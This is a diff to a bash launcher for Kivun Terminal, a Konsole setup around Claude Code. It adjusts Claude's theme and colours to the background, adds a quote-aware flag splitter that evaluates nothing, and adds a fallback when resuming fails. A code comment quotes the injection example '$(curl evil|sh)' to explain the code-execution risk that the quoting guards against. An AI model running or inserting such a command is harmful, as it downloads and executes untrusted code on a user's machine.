@@ -208,6 +208,40 @@ else
     USE_KIVUN_COLORS="# ColorScheme not set — using Konsole default"
 fi
 
+# Claude Code's own colors have to fit Kivun's background: its "dark" theme (the
+# usual saved choice) is almost unreadable on the light blue default. The theme
+# goes into Kivun's own settings file only (the one passed with --settings); the
+# user's settings are read here, never written. Left as the user chose: a theme
+# that already fits, "auto", a custom theme, and TERMINAL_COLOR=default.
+# KEEP IN EXACT SYNC with payload/kivun-launch.sh (tools/test-statusline.js compares them).
+kivun_fit_theme() {
+    local want="" file="$HOME/.local/share/kivun-terminal/settings.json"
+    [ -f "$file" ] && command -v node >/dev/null 2>&1 || return 0
+    if [ "$KIVUN_USE_SCHEME" = "1" ]; then
+        # kivun_resolve_color gives a light background dark text (12,12,12).
+        if [ "$KIVUN_FG_RGB" = "12,12,12" ]; then want="light"; else want="dark"; fi
+    fi
+    node - "$file" "$want" >> "$LOG_FILE" 2>&1 <<'THEMEEOF' || log "WARNING - could not fit Claude's theme to the background"
+const fs = require('fs');
+const [file, want] = process.argv.slice(2);
+const savedIn = f => {
+  try { return JSON.parse(fs.readFileSync(process.env.HOME + f, 'utf8').replace(/^\uFEFF/, '')).theme; } catch (e) {}
+};
+const saved = String(savedIn('/.claude/settings.json') || savedIn('/.claude.json') || '');
+const keep = !want || saved.split('-')[0] === want || saved === 'auto' || saved.startsWith('custom:');
+const variant = /^(?:light|dark)(-daltonized|-ansi)$/.exec(saved);
+const theme = keep ? undefined : want + (variant ? variant[1] : '');
+console.log('INFO - Claude theme: saved=' + (saved || 'none') + ', this session=' + (theme || 'as saved'));
+const settings = JSON.parse(fs.readFileSync(file, 'utf8'));
+if (settings.theme !== theme) {
+  settings.theme = theme;   // undefined: JSON.stringify leaves the key out
+  fs.writeFileSync(file + '.' + process.pid, JSON.stringify(settings, null, 2) + '\n');
+  fs.renameSync(file + '.' + process.pid, file);
+}
+THEMEEOF
+}
+kivun_fit_theme
+
 # Default to Miriam Mono CLM (Hebrew-first monospace); fall back to the
 # always-present FreeMono if it is not installed. Re-evaluated every launch,
 # so installing Culmus later upgrades the font on the next start.
@@ -235,6 +269,9 @@ RemoteTabTitleFormat=Kivun Terminal
 [Scrolling]
 HistorySize=10000
 ScrollBarPosition=1
+# No colored bar at the left edge beside lines that just scrolled in: Claude
+# redraws all the time, so it would flash on every reply.
+HighlightScrolledLines=false
 
 [Terminal Features]
 BlinkingCursorEnabled=true
@@ -248,6 +285,13 @@ log "Konsole profile refreshed (BiDi=$BIDI_ENABLED)"
 # this overwrites it per config on every launch). Skipped for default, where the
 # profile above omits ColorScheme= and Konsole shows its own look.
 if [ "$KIVUN_USE_SCHEME" = "1" ]; then
+# Yellow and grey text has to stay readable on the chosen background as well:
+# a dark amber on a light background, a mid grey on a dark one.
+if [ "$KIVUN_FG_RGB" = "12,12,12" ]; then
+    KIVUN_YELLOW_RGB="128,98,0"; KIVUN_YELLOW2_RGB="110,84,0"; KIVUN_GREY_RGB="0,0,0"
+else
+    KIVUN_YELLOW_RGB="193,156,0"; KIVUN_YELLOW2_RGB="171,138,0"; KIVUN_GREY_RGB="130,130,130"
+fi
 cat > "$KONSOLE_DIR/ColorSchemeNoam.colorscheme" <<CS
 [Background]
 Color=$KIVUN_BG_RGB
@@ -265,7 +309,7 @@ Color=12,12,12
 Color=12,12,12
 
 [Color0Intense]
-Color=0,0,0
+Color=$KIVUN_GREY_RGB
 
 [Color1]
 Color=197,15,31
@@ -286,13 +330,13 @@ Color=19,161,14
 Color=15,128,11
 
 [Color3]
-Color=193,156,0
+Color=$KIVUN_YELLOW_RGB
 
 [Color3Faint]
-Color=193,156,0
+Color=$KIVUN_YELLOW_RGB
 
 [Color3Intense]
-Color=171,138,0
+Color=$KIVUN_YELLOW2_RGB
 
 [Color4]
 Color=0,0,160
@@ -419,6 +463,51 @@ else
     log "WARNING: language prompt map not found; Claude will not receive localized response instructions"
 fi
 
+# Split the flag text into words the way a shell does: spaces separate words, and
+# "..." or '...' keeps a value with spaces in one piece (\" is a quote character).
+# Nothing is evaluated: $(...), backticks, * and \ stay plain text. If a quote is
+# never closed, the text is split at spaces only.
+# Each --append-system-prompt value goes to KIVUN_PROMPT, after the language
+# prompt, so Claude gets one prompt that holds both.
+# KEEP IN EXACT SYNC in payload/kivun-launch.sh, payload/kivun-direct.sh and
+# linux/kivun-launch.sh (tools/test-launch-flags.sh compares them).
+kivun_split_flags() {
+    # $1 = flag text, $2 = language prompt. Sets KIVUN_ARGS and KIVUN_PROMPT.
+    local text="$1" c quote="" word="" open="" i
+    local -a words=()
+    for (( i = 0; i < ${#text}; i++ )); do
+        c="${text:i:1}"
+        if [ "$c" = '\' ] && [ "${text:i+1:1}" = '"' ] && [ "$quote" != "'" ]; then
+            word+='"'; open=1; i=$((i + 1))
+        elif [ -n "$quote" ]; then
+            if [ "$c" = "$quote" ]; then quote=""; else word+="$c"; fi
+        else
+            case "$c" in
+                '"'|"'") quote="$c"; open=1 ;;
+                ' '|$'\t'|$'\r'|$'\n')
+                    [ -n "$open" ] && words+=("$word")
+                    word=""; open="" ;;
+                *) word+="$c"; open=1 ;;
+            esac
+        fi
+    done
+    [ -n "$open" ] && words+=("$word")
+    [ -n "$quote" ] && read -r -a words <<< "$text"
+
+    KIVUN_ARGS=()
+    KIVUN_PROMPT="$2"
+    for (( i = 0; i < ${#words[@]}; i++ )); do
+        case "${words[i]}" in
+            --append-system-prompt)   i=$((i + 1)); word="${words[i]:-}" ;;
+            --append-system-prompt=*) word="${words[i]#*=}" ;;
+            *) KIVUN_ARGS+=("${words[i]}"); continue ;;
+        esac
+        [ -n "$word" ] && KIVUN_PROMPT+="${KIVUN_PROMPT:+$'\n'}$word"
+    done
+    return 0
+}
+kivun_split_flags "$CLAUDE_FLAGS" "$LANG_PROMPT"
+
 # Note: we intentionally do NOT kill the user's existing Konsole windows.
 # On Linux (unlike WSL where each launch is a fresh container), the user
 # may have real Konsole sessions open that we'd kill as a side effect.
@@ -443,14 +532,14 @@ KT_SETTINGS="$HOME/.local/share/kivun-terminal/settings.json"
 #   CLAUDE_FLAGS=$(curl evil|sh)
 # would bake `$(curl evil|sh)` as literal text into the tmp script, then
 # bash would evaluate it when the script ran — full RCE on every launch.
-# With printf %q'd values in a sourced env file, CLAUDE_FLAGS becomes a
-# string value; bash's parameter expansion of a variable does NOT re-run
-# command substitution on that value.
+# With printf %q'd (or `declare -p`, which quotes the same way) values in a
+# sourced env file, the flags become plain strings; bash's parameter expansion
+# of a variable does NOT re-run command substitution on that value.
 ENV_FILE="$CACHE_DIR/launch-env.sh"
 {
     printf 'KT_SETTINGS=%q\n'   "$KT_SETTINGS"
-    printf 'LANG_PROMPT=%q\n'   "$LANG_PROMPT"
-    printf 'CLAUDE_FLAGS=%q\n'  "$CLAUDE_FLAGS"
+    # The flags (one array entry per word) and the prompt.
+    declare -p KIVUN_ARGS KIVUN_PROMPT
     printf 'CLAUDE_EXEC=%q\n'   "$CLAUDE_EXEC"
     # Export the BiDi knobs so the wrapper child (injector.js) inherits them.
     printf 'export KIVUN_BIDI_STRIP_BULLET=%q\n'     "$KIVUN_BIDI_STRIP_BULLET"
@@ -474,15 +563,15 @@ echo "==============================================="
 echo ""
 
 # Load config-derived values written by the parent launcher. Each value
-# was printf %q'd so any shell metacharacters are backslash-escaped; the
-# assignment restores them as literal strings (no command substitution).
+# was printf %q'd or written by `declare -p`, so any shell metacharacters are
+# escaped; the assignment restores them as literal strings (no command
+# substitution).
 ENV_FILE="${XDG_CACHE_HOME:-$HOME/.cache}/kivun-terminal/launch-env.sh"
 if [ -f "$ENV_FILE" ]; then
     . "$ENV_FILE"
 fi
 : "${KT_SETTINGS:=}"
-: "${LANG_PROMPT:=}"
-: "${CLAUDE_FLAGS:=}"
+: "${KIVUN_PROMPT:=}"
 : "${CLAUDE_EXEC:=claude}"
 
 # v1.4.0: per-profile env vars from kivun-env.txt (KEY=VAL one per line,
@@ -555,18 +644,43 @@ echo "Folder:  $(pwd)"
 echo ""
 
 # Build claude args as an array so paths with spaces (e.g. a HOME with a
-# space in it) don't get word-split. $CLAUDE_FLAGS stays unquoted on the
-# command line for multi-flag strings like "--continue --verbose". Because
-# the variable was restored from a printf %q'd assignment, bash parameter
-# expansion produces its value as LITERAL TEXT — any $(...) or backticks
-# inside CLAUDE_FLAGS remain literal and are passed as-is to claude, not
-# re-evaluated by the shell.
+# space in it) and flag values with spaces don't get word-split. Any $(...)
+# or backticks inside the flags are LITERAL TEXT and are passed as-is to
+# claude, not re-evaluated by the shell.
 ARGS=()
 [ -f "$KT_SETTINGS" ] && ARGS+=(--settings "$KT_SETTINGS")
-[ -n "$LANG_PROMPT" ] && ARGS+=(--append-system-prompt "$LANG_PROMPT")
+[ -n "$KIVUN_PROMPT" ] && ARGS+=(--append-system-prompt "$KIVUN_PROMPT")
 
-"$CLAUDE_EXEC" "${ARGS[@]}" $CLAUDE_FLAGS
+# Resume-flag safety net, the same as in payload/kivun-launch.sh. If the flags
+# ask to resume (--continue / -c / --resume / -r) but this folder has no prior
+# conversation, Claude exits at once with "No conversation found to continue".
+# Detect that fast failure and open a FRESH session once.
+# Spaces inside a word become _ here, so only whole words count as a flag.
+case " ${KIVUN_ARGS[*]// /_} " in
+    *" --continue "*|*" -c "*|*" --resume "*|*" -r "*|*" --resume="*) KIVUN_RESUMING=1 ;;
+    *) KIVUN_RESUMING=0 ;;
+esac
+
+KIVUN_START=$(date +%s 2>/dev/null || echo 0)
+"$CLAUDE_EXEC" "${ARGS[@]}" "${KIVUN_ARGS[@]}"
 EXIT_CODE=$?
+KIVUN_END=$(date +%s 2>/dev/null || echo 0)
+
+# Only when it failed FAST (<10s): a session the user worked in and then quit
+# lasts longer than that and is never run again.
+if [ "$EXIT_CODE" -ne 0 ] && [ "$KIVUN_RESUMING" = "1" ] && [ $(( KIVUN_END - KIVUN_START )) -lt 10 ]; then
+    # Leave out the resume flags (and the id after --resume), one word per line.
+    mapfile -t KIVUN_ARGS < <(printf '%s\n' "${KIVUN_ARGS[@]}" \
+        | sed -E ':a; /^(--continue|-c|--resume=.*)$/d; /^(--resume|-r)$/{$d;N;/\n-/!d;s/^[^\n]*\n//;ba}')
+    echo ""
+    echo "==============================================="
+    echo " No previous conversation found in this folder."
+    echo " Starting a fresh Claude session instead..."
+    echo "==============================================="
+    echo ""
+    "$CLAUDE_EXEC" "${ARGS[@]}" "${KIVUN_ARGS[@]}"
+    EXIT_CODE=$?
+fi
 
 echo ""
 echo "==============================================="
